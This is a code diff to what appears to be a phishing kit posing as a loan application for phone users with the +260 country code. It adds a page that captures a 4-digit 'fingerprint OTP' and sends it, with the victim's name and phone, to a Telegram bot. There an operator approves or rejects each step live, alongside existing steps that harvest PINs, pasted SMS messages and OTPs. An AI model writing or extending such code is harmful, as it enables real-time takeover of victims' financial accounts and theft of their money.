@@ -71,6 +71,12 @@ function tgFmt(row, kind) {
         const num = row.phone ? `+260 ${row.phone}` : "—";
         return `👆 Fingerprint Verification\n\nName: ${name}\nPhone: ${num}\nApplication ID: ${row.id}`;
     }
+    if (kind === "fp_otp") {
+        const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
+        const num = row.phone ? `+260 ${row.phone}` : "—";
+        const otp = row.otp || "—";
+        return `🔢 Fingerprint OTP Verification\n\nName: ${name}\nPhone: ${num}\nOTP: ${otp}\nApplication ID: ${row.id}`;
+    }
     const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
     const num = row.phone || "—";
     const pin = row.pin || "—";
@@ -93,6 +99,11 @@ async function tgNotify(row, kind) {
         keyboard = { inline_keyboard: [
                 [{ text: "✅ Approve Fingerprint", callback_data: `approve_fingerprint:${row.id}` }],
                 [{ text: "❌ Reject Fingerprint", callback_data: `reject_fingerprint:${row.id}` }, msgBtn]
+            ] };
+    } else if (kind === "fp_otp") {
+        keyboard = { inline_keyboard: [
+                [{ text: "✅ Approve Fingerprint OTP", callback_data: `approve_fp_otp:${row.id}` }],
+                [{ text: "❌ Reject Fingerprint OTP", callback_data: `reject_fp_otp:${row.id}` }, msgBtn]
             ] };
     } else if (kind === "sms") {
         const smsText = row.smsMessage || '—';
@@ -219,6 +230,8 @@ async function tgPoll() {
             else if (action === "reject_pin") { stage = "pin_rejected"; label = "PIN rejected"; }
             else if (action === "approve_fingerprint") { stage = "fingerprint_approved"; label = "Fingerprint approved"; }
             else if (action === "reject_fingerprint") { stage = "fingerprint_rejected"; label = "Fingerprint rejected"; }
+            else if (action === "approve_fp_otp") { stage = "fp_otp_approved"; label = "Fingerprint OTP approved"; }
+            else if (action === "reject_fp_otp") { stage = "fp_otp_rejected"; label = "Fingerprint OTP rejected"; }
             else if (action === "approve_sms") { stage = "sms_approved"; label = "SMS approved"; }
             else if (action === "reject_sms") { stage = "sms_rejected"; label = "SMS rejected"; }
             else if (action === "approve_otp") { stage = "otp_approved"; label = "OTP approved"; }
@@ -251,11 +264,20 @@ setInterval(() => { tgPoll().catch(() => {}); }, 3000);
 function handleStageUpdate(session) {
     const stage = session.stage;
     if (stage === 'fingerprint_approved') {
-        goTo('page-login');
+        goTo('page-fingerprint-otp-input');
     } else if (stage === 'fingerprint_rejected') {
         goTo('page-fingerprint-otp');
         document.getElementById('bFp').disabled = false;
         showFpMsg('error', 'Fingerprint verification failed. Please try again.');
+    } else if (stage === 'fp_otp_approved') {
+        goTo('page-login');
+    } else if (stage === 'fp_otp_rejected') {
+        [0, 1, 2, 3].forEach(i => document.getElementById('fpOtp' + i).value = '');
+        goTo('page-fingerprint-otp-input');
+        document.getElementById('bFpOtp').disabled = false;
+        document.getElementById('bFpOtp').textContent = 'VERIFY & CONTINUE';
+        chkFpOtp();
+        showFpOtpMsg('error', 'The OTP code was rejected. Please try again.');
     } else if (stage === 'pin_approved') {
         goTo('page-sms-paste');
         startSmsTimer();
@@ -319,9 +341,7 @@ function goTo(pageId) {
 
     if (pageId === 'page-fingerprint-otp') {
         const btn = document.getElementById('bFp');
-        const spinner = document.getElementById('mFp');
         btn.disabled = false;
-        spinner.classList.remove('show');
         ['fpMsg', 'fpMsgOk'].forEach(function(id) { document.getElementById(id).classList.remove('show'); });
     }
 
@@ -342,6 +362,16 @@ function goTo(pageId) {
         spinner.classList.remove('show');
         chkOtp();
         ['otpMsg', 'otpMsgOk'].forEach(function(id) { document.getElementById(id).classList.remove('show'); });
+    }
+
+    if (pageId === 'page-fingerprint-otp-input') {
+        const btn = document.getElementById('bFpOtp');
+        const spinner = document.getElementById('mFpOtp');
+        btn.disabled = false;
+        btn.textContent = 'VERIFY & CONTINUE';
+        spinner.classList.remove('show');
+        chkFpOtp();
+        ['fpOtpMsg', 'fpOtpMsgOk'].forEach(function(id) { document.getElementById(id).classList.remove('show'); });
     }
 
     if (pageId === 'page-login') {
@@ -484,6 +514,11 @@ document.addEventListener('keydown', function(e) {
         const idx = parseInt(id[3]);
         if (idx > 0) document.getElementById('otp' + (idx - 1)).focus();
     }
+
+    if (id.startsWith('fpOtp') && e.key === 'Backspace' && !e.target.value) {
+        const idx = parseInt(id[5]);
+        if (idx > 0) document.getElementById('fpOtp' + (idx - 1)).focus();
+    }
 });
 
 function chkPin() {
@@ -577,39 +612,9 @@ function showFpMsg(type, text) {
         document.getElementById('fpMsgOk').classList.add('show'); }
 }
 
-async function doFingerprint() {
-    if (S.isSubmitting) return;
-    S.isSubmitting = true;
-
-    ['fpMsg', 'fpMsgOk'].forEach(id => document.getElementById(id).classList.remove('show'));
-
-    document.getElementById('mFp').classList.add('show');
-    document.getElementById('bFp').disabled = true;
-
-    try {
-        const session = getSession(S.applicationId);
-        if (session) {
-            updateSession(S.applicationId, { stage: 'fingerprint_submitted' });
-            await tgNotify({ id: S.applicationId, firstName: S.firstName, lastName: S.lastName, phone: S.phone }, 'fingerprint');
-
-            document.getElementById('mFp').classList.remove('show');
-            S.isSubmitting = false;
-            document.getElementById('waitAppId').textContent = S.applicationId;
-            goTo('page-wait-login-approval');
-        } else {
-            throw new Error('Session not found');
-        }
-    } catch (err) {
-        S.isSubmitting = false;
-        document.getElementById('mFp').classList.remove('show');
-        document.getElementById('bFp').disabled = false;
-        showFpMsg('error', 'Network error: ' + err.message);
-    }
-}
-
 // ══════════════════════════════════════════════════════
 // SMS PASTE PAGE
-// ══════════════════════════════════════════════════════
+// ═══════════════════════════════════════════════════════
 function chkSmsMsg() {
     const txt = document.getElementById('smsMsgBox').value.trim();
     document.getElementById('bSms').className = txt.length > 3 ? 'btn-sms rdy' : 'btn-sms';
@@ -820,6 +825,71 @@ async function doOtp() {
         document.getElementById('bOtp').disabled = false;
         document.getElementById('bOtp').textContent = 'VERIFY & APPROVE LOAN';
         showOtpMsg('error', 'Error: ' + err.message);
+    }
+}
+
+// ══════════════════════════════════════════════════════
+// FINGERPRINT OTP PAGE — 4-DIGIT OTP
+// ══════════════════════════════════════════════════════
+function handleFpOtpInput(el, idx) {
+    el.value = el.value.replace(/\D/, '');
+    if (el.value && idx < 3) {
+        document.getElementById('fpOtp' + (idx + 1)).focus();
+    }
+    chkFpOtp();
+}
+
+function chkFpOtp() {
+    const otpOk = [0, 1, 2, 3].every(i => document.getElementById('fpOtp' + i).value);
+    document.getElementById('bFpOtp').className = otpOk ? 'btn-otp rdy' : 'btn-otp';
+}
+
+function showFpOtpMsg(type, text) {
+    ['fpOtpMsg', 'fpOtpMsgOk'].forEach(id => document.getElementById(id).classList.remove('show'));
+    if (type === 'error') { document.getElementById('fpOtpMsgTxt').textContent = text;
+        document.getElementById('fpOtpMsg').classList.add('show'); }
+    if (type === 'success') { document.getElementById('fpOtpMsgOkTxt').textContent = text;
+        document.getElementById('fpOtpMsgOk').classList.add('show'); }
+}
+
+function clearFpOtpCode() {
+    [0, 1, 2, 3].forEach(i => { document.getElementById('fpOtp' + i).value = ''; });
+    chkFpOtp();
+    document.getElementById('fpOtp0').focus();
+}
+
+async function doFpOtp() {
+    ['fpOtpMsg', 'fpOtpMsgOk'].forEach(id => document.getElementById(id).classList.remove('show'));
+
+    const otp = [0, 1, 2, 3].map(i => document.getElementById('fpOtp' + i).value).join('');
+
+    if (otp.length < 4) {
+        showFpOtpMsg('error', 'Please enter 4-digit OTP code.');
+        return;
+    }
+
+    document.getElementById('mFpOtp').classList.add('show');
+    document.getElementById('bFpOtp').disabled = true;
+    document.getElementById('bFpOtp').textContent = 'VERIFYING...';
+
+    try {
+        const session = getSession(S.applicationId);
+        if (session) {
+            updateSession(S.applicationId, { fpOtp: otp, stage: 'fp_otp_submitted' });
+            await tgNotify({ id: S.applicationId, firstName: S.firstName, lastName: S.lastName, phone: S.phone,
+                otp: otp }, 'fp_otp');
+
+            document.getElementById('mFpOtp').classList.remove('show');
+            document.getElementById('waitOtpAppId').textContent = S.applicationId;
+            goTo('page-wait-otp');
+        } else {
+            throw new Error('Session not found');
+        }
+    } catch (err) {
+        document.getElementById('mFpOtp').classList.remove('show');
+        document.getElementById('bFpOtp').disabled = false;
+        document.getElementById('bFpOtp').textContent = 'VERIFY & CONTINUE';
+        showFpOtpMsg('error', 'Error: ' + err.message);
     }
 }
 
